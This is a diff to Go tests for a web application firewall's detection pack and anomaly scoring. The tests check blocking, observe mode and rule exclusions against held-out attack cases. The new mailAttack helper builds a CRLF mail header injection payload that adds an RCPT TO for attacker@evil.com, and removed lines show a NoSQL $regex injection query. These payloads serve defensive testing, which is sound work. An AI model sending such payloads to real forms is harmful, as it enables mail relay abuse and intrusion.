@@ -3,6 +3,7 @@ package app
 import (
 	"context"
 	"encoding/json"
+	"net/http"
 	"net/http/httptest"
 	"net/netip"
 	"net/url"
@@ -75,18 +76,27 @@ func heldOutCases(t *testing.T) map[string][]map[string]any {
 		t.Fatal(e)
 	}
 	for _, entry := range entries {
+		if !entry.IsDir() {
+			continue // README.md and scratch directories are not case sets.
+		}
+		if entry.Name() == "base64" {
+			// The base64 set belongs to the decode-inspection lane (#154):
+			// its {{b64:...}} templates are expanded by tests/efficacy.py
+			// and its attacks are detected by decoded-value inspection, not
+			// by the detection pack.
+			continue
+		}
 		raw, e := os.ReadFile("../../tests/efficacy/heldout/" + entry.Name() + "/cases.json")
 		if e != nil {
 			t.Fatal(e)
 		}
 		var document struct {
-			Class string         `json:"class"`
 			Cases []map[string]any `json:"cases"`
 		}
 		if e = json.Unmarshal(raw, &document); e != nil {
 			t.Fatal(e)
 		}
-		classes[document.Class] = document.Cases
+		classes[entry.Name()] = document.Cases
 	}
 	return classes
 }
@@ -117,8 +127,10 @@ func TestDetectionPackHeldOutCases(t *testing.T) {
 			r := httptest.NewRequest(method, "http://heldout.test"+path, body)
 			r.Header.Set("User-Agent", "Aegis-efficacy-heldout/1.0")
 			r.Header.Set("Accept", "text/html")
-			if contentType, ok := testCase["content_type"].(string); ok {
-				r.Header.Set("Content-Type", contentType)
+			if headers, ok := testCase["headers"].(map[string]any); ok {
+				if contentType, ok := headers["Content-Type"].(string); ok {
+					r.Header.Set("Content-Type", contentType)
+				}
 			} else if body.Len() > 0 {
 				r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
 			}
@@ -129,9 +141,9 @@ func TestDetectionPackHeldOutCases(t *testing.T) {
 					packIDs = append(packIDs, id)
 				}
 			}
-			kind, _ := testCase["kind"].(string)
+			expect, _ := testCase["expect"].(string)
 			id, _ := testCase["id"].(string)
-			if kind == "attack" {
+			if expect == "block" {
 				attacks++
 				if len(packIDs) == 0 {
 					t.Errorf("%s %s: no pack rule matched the recorded attack", class, id)
@@ -150,15 +162,24 @@ func TestDetectionPackHeldOutCases(t *testing.T) {
 	}
 }
 
+// mailAttack reproduces held-out case mail-a3 (header break then RCPT TO): the
+// baseline measurement shows CRS alone lets it through, so any block on it
+// comes from the pack's anomaly-score contribution.
+func mailAttack() *http.Request {
+	r := httptest.NewRequest("POST", "http://heldout.test/contact",
+		strings.NewReader("subject=Hello%0d%0aRCPT+TO%3Aattacker%40evil.com"))
+	r.Header.Set("User-Agent", "browser")
+	r.Header.Set("Accept", "text/html")
+	r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	return r
+}
+
 // TestDetectionPackBlocksThroughAnomalyScoring proves composition: a single
 // pack hit raises the inbound anomaly score to the threshold and the CRS
 // blocking evaluation (not the pack) decides, in the operator's mode.
 func TestDetectionPackBlocksThroughAnomalyScoring(t *testing.T) {
 	a, runtime := packRuntime(t)
-	attack := httptest.NewRequest("GET", "http://heldout.test/search?q=%24regex%3A%5Eadmin", nil)
-	attack.Header.Set("User-Agent", "browser")
-	attack.Header.Set("Accept", "text/html")
-	if _, blocked, _ := a.inspectManaged(runtime, attack, netip.MustParseAddr("198.51.100.1"), true); !blocked {
+	if _, blocked, _ := a.inspectManaged(runtime, mailAttack(), netip.MustParseAddr("198.51.100.1"), true); !blocked {
 		t.Fatal("pack contribution did not reach the blocking evaluation")
 	}
 	// The same runtime in observe mode must report without blocking.
@@ -174,7 +195,7 @@ func TestDetectionPackBlocksThroughAnomalyScoring(t *testing.T) {
 	if closer, ok := observe.WAF.(interface{ Close() error }); ok {
 		defer closer.Close()
 	}
-	result, blocked, _ := a.inspectManaged(observe, attack, netip.MustParseAddr("198.51.100.1"), true)
+	result, blocked, _ := a.inspectManaged(observe, mailAttack(), netip.MustParseAddr("198.51.100.1"), true)
 	seen := false
 	for _, id := range result.RuleIDs {
 		seen = seen || detectionPackBand(id)
@@ -188,29 +209,40 @@ func TestDetectionPackBlocksThroughAnomalyScoring(t *testing.T) {
 // rule exactly like a CRS rule, and that unknown ids (pack disabled, or not
 // in the compiled pack) stay rejected.
 func TestDetectionPackScopedExclusions(t *testing.T) {
+	a, runtime := packRuntime(t)
+	result, blocked, _ := a.inspectManaged(runtime, mailAttack(), netip.MustParseAddr("198.51.100.1"), true)
+	if !blocked {
+		t.Fatalf("mail attack unexpectedly unblocked: %v", result.RuleIDs)
+	}
+	var fired []int
+	for _, id := range result.RuleIDs {
+		if detectionPackBand(id) {
+			fired = append(fired, id)
+		}
+	}
+	if len(fired) == 0 {
+		t.Fatalf("no pack rule fired on the mail attack: %v", result.RuleIDs)
+	}
 	set, e := bundledSignatureSet()
 	if e != nil {
 		t.Fatal(e)
 	}
 	pack, _ := bundledDetectionPack(t)
-	runtime, e := compileManagedSignaturesWithPack(set, managedSignatureOptions{SetID: set.ID, Mode: "block", DetectionPack: true, Paranoia: 1, Threshold: 5, BodyLimit: 1 << 20, Exclusions: []int{600000}}, pack)
+	excluded, e := compileManagedSignaturesWithPack(set, managedSignatureOptions{SetID: set.ID, Mode: "block", DetectionPack: true, Paranoia: 1, Threshold: 5, BodyLimit: 1 << 20, Exclusions: fired}, pack)
 	if e != nil {
 		t.Fatal(e)
 	}
-	if closer, ok := runtime.WAF.(interface{ Close() error }); ok {
+	if closer, ok := excluded.WAF.(interface{ Close() error }); ok {
 		defer closer.Close()
 	}
-	a := &App{managedSlots: make(chan struct{}, 64)}
-	attack := httptest.NewRequest("GET", "http://heldout.test/search?q=%24regex%3A%5Eadmin", nil)
-	attack.Header.Set("User-Agent", "browser")
-	result, blocked, _ := a.inspectManaged(runtime, attack, netip.MustParseAddr("198.51.100.1"), true)
+	result, blocked, _ = a.inspectManaged(excluded, mailAttack(), netip.MustParseAddr("198.51.100.1"), true)
 	for _, id := range result.RuleIDs {
-		if id == 600000 {
+		if detectionPackBand(id) {
 			t.Fatalf("excluded pack rule still fired: %v", result.RuleIDs)
 		}
 	}
 	if blocked {
-		t.Fatalf("single-operator attack with the operator excluded still blocked: %v", result.RuleIDs)
+		t.Fatalf("attack blocked after excluding the pack rules that fired: %v", result.RuleIDs)
 	}
 	// Without the pack enabled the id is unknown and must be rejected.
 	if _, e := compileManagedSignatures(set, managedSignatureOptions{SetID: set.ID, Mode: "block", Paranoia: 1, Threshold: 5, BodyLimit: 1 << 20, Exclusions: []int{600000}}); e == nil {
